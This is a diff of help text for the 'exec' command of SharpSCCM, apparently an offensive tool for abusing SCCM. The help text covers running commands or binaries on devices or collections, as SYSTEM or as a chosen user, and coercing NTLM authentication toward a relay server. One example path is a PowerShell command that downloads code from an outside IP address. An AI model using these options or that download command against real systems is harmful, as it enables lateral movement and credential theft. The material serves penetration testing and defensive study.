@@ -12,30 +12,33 @@ Permitted security roles:
 SharpSCCM exec [options]
 
 Options:
-  -d, --device <device>                       The ResourceName of the device to execute a command, binary, or script on or receive
-                                              NTLM authentication from
-  -i, --collection-id <collection-id>         The CollectionID of the device or user collection to execute a command, binary, or
-                                              script on or receive NTLM authentication from
-  -n, --collection-name <collection-name>     The name of the device or user collection to execute a command, binary, or script on or
-                                              receive NTLM authentication from
-  -p, --path <path>                           The command or the UNC path of the binary/script to execute (e.g., "powershell iwr
-                                              http://192.168.57.130/a", "C:\Windows\System32\calc.exe",
-                                              "\\site-server.domain.com\Sources$\my.exe")
-  -r, --relay-server <relay-server>           The NetBIOS name, IP address, or if WebClient is enabled on the targeted client device,
-                                              the IP address and port (e.g., "192.168.1.1@8080") of the relay/capture server (default:
-                                              the machine running SharpSCCM)
-  -rid, --resource-id <resource-id>           The unique ResourceID of the device or user to execute a command, binary, or script on
-                                              or receive NTLM authentication from
-  -s, --run-as-system                         Execute the application in the SYSTEM context (default: logged on user)
-  -t, --collection-type <device|user>         The type of the collection ("device" or "user")
-  -u, --user <user>                           The UniqueUserName of the user to execute an application as or receive NTLM
-                                              authentication from (e.g., "APERTURE\cave.johnson")
-  -mp, --management-point <management-point>  The IP address, FQDN, or NetBIOS name of the management point to connect to (default:
-                                              the current management point of the client running SharpSCCM)
-  -sc, --site-code <site-code>                The three character site code (e.g., "PS1") (default: the site code of the client
-                                              running SharpSCCM)
-  --debug                                     Print debug messages for troubleshooting
-  -?, -h, --help                              Show help and usage information
+  -d, --device <device>                    The ResourceName of the device to execute a command, binary, or script on or
+                                           receive NTLM authentication from
+  -i, --collection-id <collection-id>      The CollectionID of the device or user collection to execute a command,
+                                           binary, or script on or receive NTLM authentication from
+  -n, --collection-name <collection-name>  The name of the device or user collection to execute a command, binary, or
+                                           script on or receive NTLM authentication from
+  -p, --path <path>                        The command or the UNC path of the binary/script to execute (e.g.,
+                                           "powershell iwr http://192.168.57.130/a", "C:\Windows\System32\calc.exe",
+                                           "\\site-server.domain.com\Sources$\my.exe")
+  -r, --relay-server <relay-server>        The NetBIOS name, IP address, or if WebClient is enabled on the targeted
+                                           client device, the IP address and port (e.g., "192.168.1.1@8080") of the
+                                           relay/capture server (default: the machine running SharpSCCM)
+  -rid, --resource-id <resource-id>        The unique ResourceID of the device or user to execute a command, binary, or
+                                           script on or receive NTLM authentication from
+  -s, --run-as-system                      Execute the application in the SYSTEM context (default: logged on user)
+  -t, --collection-type <device|user>      The type of the collection ("device" or "user")
+  -u, --user <user>                        The UniqueUserName of the user to execute an application as or receive NTLM
+                                           authentication from (e.g., "APERTURE\cave.johnson")
+  -sc, --site-code <site-code>             The three character site code (e.g., "PS1") (default: the site code of the
+                                           client running SharpSCCM)
+  -sms, --sms-provider <sms-provider>      The IP address, FQDN, or NetBIOS name of the SMS Provider to connect to
+                                           (default: the current management point of the client running SharpSCCM)
+  -w, --wait-time <wait-time>              The time (in seconds) to wait for the deployment to execute before cleaning
+                                           up (default: 120)
+  --debug                                  Print debug messages for troubleshooting
+  --no-banner                              Do not display banner in command output
+  -?, -h, --help                           Show help and usage information
 ```
 ### Examples
 Execute `calc.exe` on the `CAVE-JOHNSON-PC` device in the context of the currently logged on user:
